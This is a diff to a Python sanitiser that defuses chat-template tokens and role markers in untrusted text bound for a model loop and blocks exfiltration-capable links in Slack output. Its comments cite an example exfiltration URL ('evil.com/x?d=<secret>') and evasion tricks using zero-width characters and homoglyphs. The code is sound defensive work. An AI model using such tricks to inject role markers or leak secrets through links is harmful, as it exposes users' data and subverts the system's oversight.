@@ -27,16 +27,34 @@ _REMOVED_CATEGORIES = frozenset({"Cc", "Cf", "Cs"})
 # Order matters: no replacement can form a match for a later (or the same) rule, and every replacement uses
 # only whitelist_text characters, because whitelist_text re-runs these after dropping characters.
 _NEUTRALISE: list[tuple[re.Pattern[str], str]] = [
-    (re.compile(r"<\|[^|\n]{0,40}\|>"), "(marker)"),  # chat-template tokens: <|im_start|>, <|channel|> ...
+    # Chat-template tokens (<|im_start|>, <|channel|> ...). Unbounded but linear: the body cannot contain '|'.
+    (re.compile(r"<\|[^|\n]*\|>"), "(marker)"),
     (re.compile(r"(?i)\[/?inst\]|<</?sys>>"), "(marker)"),
     (re.compile(r"[<>‹›«»〈〉⟨⟩❮❯]{3,}"), " "),
     # No trailing \b: truncation could otherwise turn "log endless" into a fresh "log end...".
     (re.compile(r"(?i)\blog[\s_-]*(?:begin|end)"), "(sentinel)"),
+    # ASCII role words only. Homoglyphs ("system:" with a Cyrillic dze) are not chased here; whitelist_text,
+    # which every attacker-influenced string bound for the privileged loop goes through, drops them.
     (re.compile(r"(?i)\b(system|assistant|user|developer|human|tool|function)\s*:"), r"\1 -"),
 ]
 _WHITELIST_REJECT = re.compile(r"[^A-Za-z0-9 .,:;_\-/()=%#@+'\"]")
 
-_URL = re.compile(r"(?i)(?<![A-Za-z0-9+.\-])(?:[a-z][a-z0-9+.\-]*://|www\.)[^\s<>\"'`]+")
+_URL_BODY = r"[^\s<>\"'`]+"
+# What the scorer counts as a link: schemes people actually link to, opaque schemes that run or embed
+# content, and `www.` hosts.
+_URL = re.compile(
+    r"(?i)(?<![A-Za-z0-9+.\-])(?:(?:https?|ftps?|wss?|sftp|ssh|git|file)://|(?:mailto|javascript|data|vbscript):"
+    rf"|www\.){_URL_BODY}"
+)
+# What Slack output must not carry: the above plus any other `scheme://`.
+_ANY_SCHEME_URL = re.compile(
+    rf"(?i)(?<![A-Za-z0-9+.\-])(?:[a-z][a-z0-9+.\-]*://|(?:mailto|javascript|data|vbscript):|www\.){_URL_BODY}"
+)
+# Scheme-less `host.tld/path` (or `?query`, `#frag`, `:port/`): Slack links these, so `evil.com/x?d=<secret>`
+# is as much an exfiltration channel as a full URL. A bare `main.py:42` has no path and is left alone.
+_BARE_HOST_URL = re.compile(
+    rf"(?<![A-Za-z0-9.@/:\-])(?P<host>[A-Za-z0-9\-]+(?:\.[A-Za-z0-9\-]+)+)(?=(?::[0-9]{{1,5}})?[/?#]){_URL_BODY}"
+)
 _URL_TRAILING = ".,;:!?)]}'\""
 # Userinfo runs to the last '@' before the path, as browsers parse it; '\' ends the authority as in browsers.
 _URL_HOST = re.compile(
@@ -81,17 +99,21 @@ def _finish(text: str, max_len: int) -> str:
     return text[: max_len - len(TRUNCATION_MARK)].rstrip() + TRUNCATION_MARK
 
 
+def _normalise(text: str) -> str:
+    # A bare CR rewrites the visible terminal line, hiding what follows from a human reading the same log.
+    text = re.sub(r"\r\n?|[\u2028\u2029]", "\n", text)
+    text = _ANSI.sub("", text)
+    # Strip before NFKC so removed characters cannot split a sequence NFKC would compose on a second pass.
+    # No strip is needed after it: no code point's NFKC form contains a removed character (a test scans them
+    # all), and composition only ever produces letters.
+    return unicodedata.normalize("NFKC", _strip_invisible(text))
+
+
 def clean_untrusted(text: str, max_len: int) -> str:
     """Strip escapes and invisible characters, defuse sentinels and role markers, collapse whitespace and
     cap at `max_len` characters (a cut ends in "...")."""
     _check_max_len(max_len)
-    # A bare CR rewrites the visible terminal line, hiding what follows from a human reading the same log.
-    text = re.sub(r"\r\n?|[\u2028\u2029]", "\n", text)
-    text = _ANSI.sub("", text)
-    # Strip before NFKC so removed characters cannot split a sequence NFKC would compose on a second pass,
-    # and after it because compatibility mappings can surface new characters to remove.
-    text = _strip_invisible(unicodedata.normalize("NFKC", _strip_invisible(text)))
-    return _finish(text, max_len)
+    return _finish(_normalise(text), max_len)
 
 
 def wrap_untrusted(text: str, session: str, max_len: int = 1500) -> str:
@@ -122,9 +144,12 @@ def _url_host(url: str) -> str:
 def safe_for_slack(text: str, allowed_hosts: Iterable[str]) -> str:
     """Make text safe to post: no links/images that unfurl or exfiltrate, no mass mentions, no Slack markup.
 
-    Bare URLs survive only when their host is exactly in `allowed_hosts` (case-insensitive, no subdomains).
+    URLs survive only when their host is exactly in `allowed_hosts` (case-insensitive, no subdomains).
     """
     hosts = {h.lower().rstrip(".") for h in allowed_hosts}
+    # Normalise first so invisible characters ("https<ZWSP>://", "@<ZWSP>channel") and fullwidth look-alikes
+    # cannot hide a link or mention from the rules below; Slack's own parser would see through them.
+    text = _normalise(text)
     text = _SLACK_LINK.sub(r"\2", text)
     text = _SLACK_SPECIAL.sub("", text)
     # Repeat until stable: removing one link can expose another ("[[a](b)](c)").
@@ -139,5 +164,14 @@ def safe_for_slack(text: str, allowed_hosts: Iterable[str]) -> str:
         tail = m.group()[len(url) :]
         return (url if _url_host(url) in hosts else "[link removed]") + tail
 
-    text = _URL.sub(keep_allowed, text)
+    text = _ANY_SCHEME_URL.sub(keep_allowed, text)
+
+    def keep_allowed_bare(m: re.Match[str]) -> str:
+        host = m["host"].lower()
+        # Only a letters TLD is a link to Slack; `10.0.0.1/24` and `v1.2/x` are evidence, not hosts.
+        if host in hosts or not host.rsplit(".", 1)[1].isalpha():
+            return m.group()
+        return "[link removed]"
+
+    text = _BARE_HOST_URL.sub(keep_allowed_bare, text)
     return text.replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
